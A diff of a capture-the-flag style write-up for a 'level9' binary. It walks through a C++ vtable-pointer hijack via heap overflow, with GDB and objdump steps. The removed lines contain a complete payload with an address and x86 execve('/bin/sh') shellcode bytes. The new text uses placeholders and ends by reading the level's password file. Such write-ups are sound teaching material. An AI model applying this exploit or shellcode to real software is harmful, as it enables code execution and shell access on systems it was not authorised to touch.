@@ -1,396 +1,212 @@
 # Intro
 
-This section explains how each important value inside the payload was discovered using reverse engineering and GDB analysis.
+This guide describes the process used to exploit a C++ virtual pointer (vptr) overwrite vulnerability in the level9 executable. The vulnerability is caused by an unbounded memory copy into a heap-allocated C++ object, allowing an attacker to overflow into adjacent heap chunks.
 
-Payload:
+The objective is to overflow the first object, overwrite the vptr of an adjacent second object, and redirect execution to a shellcode payload when the program attempts to call a virtual method.
+
+# Exploit
+
+The level9 binary contains a heap-based buffer overflow flaw involving C++ objects. When C++ objects with virtual methods are allocated on the heap, the compiler automatically inserts a hidden Virtual Table Pointer (vptr) at the very beginning of the object in memory.
+
+The exploit abuses a buffer overflow to:
+
+* Fill the first object's buffer.
+* Overflow into the adjacent second object.
+* Overwrite the second object's vptr with an attacker-controlled heap address.
+* Forge a fake Virtual Table (vtable) inside the first object.
+* Redirect execution flow to shellcode when the virtual method is called.
+
+---
+
+## Type of Exploit
+
+C++ Virtual Table (vptr) Hijacking via Heap Overflow
+
+In C++, virtual functions are resolved dynamically at runtime using a vtable.
+
+Every object of a polymorphic class contains a vptr (usually located in the first 4 bytes of the object) that points to an array of function pointers (the vtable). When a virtual function is called, the program reads the vptr, looks up the correct function pointer in the vtable, and jumps to it.
+
+By overwriting the vptr of an object, an attacker can trick the program into using a fake vtable. When the program attempts to call a legitimate virtual function, it instead dereferences the fake vtable and executes the attacker's payload.
+
+---
+
+# Step by step
+
+Step 0 – Execute the Binary
+
+Start the binary normally to understand its expected input:
 
 ```bash
-./level9 $(python -c 'print("\x0c\xa0\x04\x08" + "A"*104 + "\x0c\xa0\x04\x08" + "\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80")')
+./level9 AAAA
 ```
 
-# Step by step guide
+---
 
-## Step 1 — Find the Object Allocation Size
+## Step 1 – Finding Allocation size in disassembly
 
-The first thing to identify is:
-
-```text
-How large is the vulnerable heap object?
-```
-
-Open the binary in GDB:
+Before exploiting, we need to determine how large the vulnerable heap objects are. We can do this by examining the disassembly:
 
 ```bash
-gdb ./level9
+objdump -d level9
 ```
 
-Disassemble `main`:
+Look at the main function for calls to the C++ memory allocator, operator new. In disassembly, this appears as a call to _Znwj.
 
-```gdb
-disassemble main
-```
-
-You will find an allocation similar to:
-
-```asm
+```bash
 movl   $0x6c, (%esp)
 call   0x80484b0 <_Znwj@plt>
 ```
 
-This means:
+### Result
+The instruction `movl $0x6c, (%esp)` pushes the allocation size onto the stack before calling new.
+The object size is: `0x6c = 108 bytes`.
+
+---
+
+## Step 2 – Calculating Padding Size
+
+C++ objects on 32-bit systems begin with the hidden virtual pointer:
 
 ```text
-operator new(0x6c)
+[ vptr (4 bytes) ][ object fields / data buffer ]
 ```
 
-The object size is therefore:
+Because the total object size is 108 bytes, the space available for data after the vptr is:
+```text
+108 - 4 = 104 bytes.
+```
+
+### Result
+To cleanly overflow Object A and reach the exact start of Object B (where Object B's vptr lives), we need exactly 104 bytes of padding.
+Padding payload: `"A" * 104`
+
+---
+
+## Step 3 – Locating Virtual Call via Disassembly
+
+We need to confirm exactly how the program dispatches the virtual function, so we know how it will use our overwritten pointer.
+
+```bash
+objdump -d level9
+```
+
+Look for the standard indirect call sequence used for C++ virtual dispatch:
+
+```bash
+mov    (%eax), %edx     ; Load the object's vtable pointer (vptr) into EDX
+mov    (%edx), %edx     ; Dereference the vtable to get the first function pointer
+call   *%edx            ; Jump to the function
+```
+
+### Result
+This sequence confirms the exploit path. If we overwrite Object B's vptr with a heap address we control, `%edx` will load our fake function pointer, and `call *%edx`¸ will execute our payload.
+
+---
+
+## Step 4 – Locating Heap Address (Dynamic Analysis)
+
+While objdump shows us the logic, we must use GDB to find the exact memory address where our payload lands on the heap.
+
+```bash
+gdb -q ./level9
+(gdb) break *main
+(gdb) run AAAA
+```
+
+Step through the allocations using nexti until the new operator returns.
+Inspect the `EAX register` (which holds the return value of allocations):
+
+```bash
+(gdb) info registers
+```
+
+Inspect the memory around this address:
+```bash
+x/32wx [HEAP_ADDRESS]
+```
+
+### Result
+The user-controlled data starts at [TARGET_HEAP_ADDRESS]. This becomes our target execution address.
+
+---
+
+## Step 5 – Payload Construction
+
+The exploit payload is constructed as follows:
 
 ```text
-0x6c = 108 bytes
+[ Fake Function Pointer ] + [ 104 bytes Padding ] + [ Overwritten vptr ] + [ Shellcode ]
+```
+
+1. Fake Function Pointer ([TARGET_HEAP_ADDRESS])
+Placed at the very beginning of the buffer. This acts as our fake vtable.
+
+2. Padding ("A" * 104)
+Fills the remainder of Object A so we perfectly align with Object B.
+
+3. Overwritten vptr ([TARGET_HEAP_ADDRESS])
+This overwrites Object B's vptr, tricking the program into believing the vtable is located at the start of our payload.
+
+4. Shellcode
+Standard x86 Linux `execve("/bin/sh")` shellcode.
+
+Assambled paylode is:
+
+```bash
+./level9 $(python -c 'print("[TARGET_HEAP_ADDRESS]" + "A"*104 + "[TARGET_HEAP_ADDRESS]" + "[SHELLCODE]")')
 ```
 
 ---
 
-## Step 2 — Deduce the Padding Size
+## Step 6 - Run the Payload
 
-C++ objects on 32-bit systems usually begin with:
-
-```text
-[vptr][object fields]
-```
-
-The virtual pointer (`vptr`) occupies:
-
-```text
-4 bytes
-```
-
-So:
-
-```text
-108 - 4 = 104
-```
-
-This reveals the padding length:
-
-```python
-"A"*104
-```
-
-Purpose:
-
-```text
-Fill Object A completely until reaching Object B's vptr.
+```bash
+./level9 $(python -c 'print("[TARGET_HEAP_ADDRESS]" + "A"*104 + "[TARGET_HEAP_ADDRESS]" + "[SHELLCODE]")')
 ```
 
 ---
 
-## Step 3 — Locate the Heap Address
+## Step 7 – Retrieve the Password
 
-The payload uses:
-
-```text
-0x0804a00c
-```
-
-This value is discovered dynamically.
-
-Set a breakpoint after heap allocation:
-
-```gdb
-break *main
-run AAAA
-```
-
-Step through allocations:
-
-```gdb
-nexti
-nexti
-```
-
-Inspect registers:
-
-```gdb
-info registers
-```
-
-Usually the heap pointer returned from `new` is stored in:
-
-```text
-EAX
-```
+After successful execution, the password may be retrieved as instructed in the subject.
 
 Example:
 
-```text
-eax            0x804a008
+```bash
+cat /home/user/level9/.pass
 ```
 
-Now inspect nearby heap memory:
-
-```gdb
-x/32wx 0x804a000
-```
-
-Example:
-
-```text
-0x804a008:  0x08048848
-0x804a00c:  0x41414141
-```
-
-The shellcode begins at:
-
-```text
-0x0804a00c
-```
-
-This becomes the fake vtable address and execution target.
-
-Little-endian encoding:
-
-```text
-0x0804a00c → \x0c\xa0\x04\x08
-```
+The password should then be recorded for use in the next level.
 
 ---
 
-## Step 4 — Confirm Heap Layout
-
-To verify the overflow reaches the next object:
-
-Run with a cyclic pattern or repeated bytes:
+# Final Exploit Walkthrough
 
 ```bash
-run $(python -c 'print("A"*120)')
+./level9 $(python -c 'print("[TARGET_HEAP_ADDRESS]" + "A"*104 + "[TARGET_HEAP_ADDRESS]" + "[SHELLCODE]")')
 ```
+---
 
-Then inspect heap memory:
+Summary Cheat Sheet
 
-```gdb
-x/40wx 0x0804a000
-```
-
-You will eventually observe:
-
-```text
-0x41414141
-```
-
-inside the neighboring object.
-
-This confirms:
-
-```text
-Object A overflow → Object B vptr overwrite
-```
+Payload Field   | Value                   | Source / Discovery Method
+----------------|-------------------------|-----------------------------------------
+Object Size     | 108 bytes               | Found via objdump -d
+Padding         | 104 bytes               | Object Size (108) minus vptr size (4)
+Heap Address    | [TARGET_HEAP_ADDRESS]   | Found dynamically via GDB heap inspection
+Target Overwrite| Object B's vptr         | Offset 108 bytes from start
+Shellcode       | [SHELLCODE]             | Standard x86 execve shellcode
 
 ---
 
-## Step 5 — Locate the Virtual Call
+# Why This Works
 
-Disassemble the vulnerable method:
+The hijack: The program calls the virtual function on Object B. It looks at Object B's overwritten vptr and goes to [TARGET_HEAP_ADDRESS].
 
-```gdb
-disassemble main
-```
+The fake vtable: At [TARGET_HEAP_ADDRESS], the program expects to find a function pointer. It reads the first 4 bytes and treats that as the address to jump to.
 
-Eventually you will find an indirect call similar to:
-
-```asm
-mov    (%eax), %edx
-mov    (%edx), %edx
-call   *%edx
-```
-
-This is the critical C++ virtual dispatch sequence.
-
-Explanation:
-
-| Instruction | Meaning |
-|---|---|
-| `mov (%eax), %edx` | Load object's vtable pointer |
-| `mov (%edx), %edx` | Load first virtual function |
-| `call *%edx` | Jump to function pointer |
-
-If we overwrite the object's vptr:
-
-```text
-Object->vptr = 0x0804a00c
-```
-
-then execution follows our fake structure instead.
-
+The jump: The program jumps to [TARGET_HEAP_ADDRESS] and begins executing instructions, eventually sliding into the shellcode.
 ---
-
-## Step 6 — Understand Why the Address Appears Twice
-
-The payload contains:
-
-```text
-\x0c\xa0\x04\x08
-```
-
-two times.
-
-### First occurrence
-
-Placed at start of payload:
-
-```text
-Fake function pointer
-```
-
-The CPU eventually interprets this as:
-
-```text
-Function address to execute
-```
-
----
-
-### Second occurrence
-
-Placed after 104 bytes:
-
-```text
-Overwrite Object B's vptr
-```
-
-This tricks the program into believing:
-
-```text
-The vtable is located at 0x0804a00c
-```
-
----
-
-## Step 7 — Verify the Corruption
-
-After overflow execution:
-
-Inspect the corrupted object:
-
-```gdb
-x/16wx 0x0804a070
-```
-
-You should see:
-
-```text
-0x0804a00c
-```
-
-inside the overwritten vptr field.
-
-This confirms successful control-flow corruption.
-
----
-
-## Step 8 — Understand the Shellcode
-
-The final bytes:
-
-```text
-\x31\xc0\x50\x68\x2f\x2f\x73\x68...
-```
-
-are standard Linux x86 shellcode.
-
-Disassemble it using:
-
-```bash
-echo -ne "\x31\xc0\x50\x68\x2f\x2f\x73\x68" > shellcode.bin
-ndisasm -b32 shellcode.bin
-```
-
-Typical instructions:
-
-| Opcode | Meaning |
-|---|---|
-| `xor eax,eax` | Clear register |
-| `push //sh` | Push string |
-| `push /bin` | Push string |
-| `mov ebx,esp` | Point to string |
-| `int 0x80` | System call |
-
-Final effect:
-
-```c
-execve("/bin/sh")
-```
-
----
-
-# Full Exploit Logic
-
-## Memory Layout Before Overflow
-
-```text
-[ Object A ][ Object B ]
-```
-
----
-
-## After Overflow
-
-```text
-[ Fake vtable + shellcode ][ Corrupted Object B ]
-```
-
-Where:
-
-```text
-ObjectB->vptr = 0x0804a00c
-```
-
----
-
-## Virtual Call Execution
-
-Program executes:
-
-```asm
-call *%edx
-```
-
-But `%edx` now resolves into attacker-controlled heap memory.
-
-Execution jumps directly into shellcode.
-
----
-
-# Quick Reference Table
-
-| Payload Field | Source | How It Was Found |
-|---|---|---|
-| `104` | Object size minus vptr | `new(0x6c)` analysis |
-| `0x0804a00c` | Heap buffer address | GDB heap inspection |
-| repeated address | Fake vtable + fake function pointer | Virtual dispatch analysis |
-| shellcode | Linux x86 execve payload | Standard shellcode |
-
----
-
-# Minimal GDB Workflow
-
-```gdb
-gdb ./level9
-disassemble main
-break *main
-run AAAA
-info registers
-x/40wx 0x0804a000
-```
-
-Useful commands:
-
-```gdb
-info proc mappings
-x/20wx ADDRESS
-info registers
-bt
-```
 
 # Pass
 
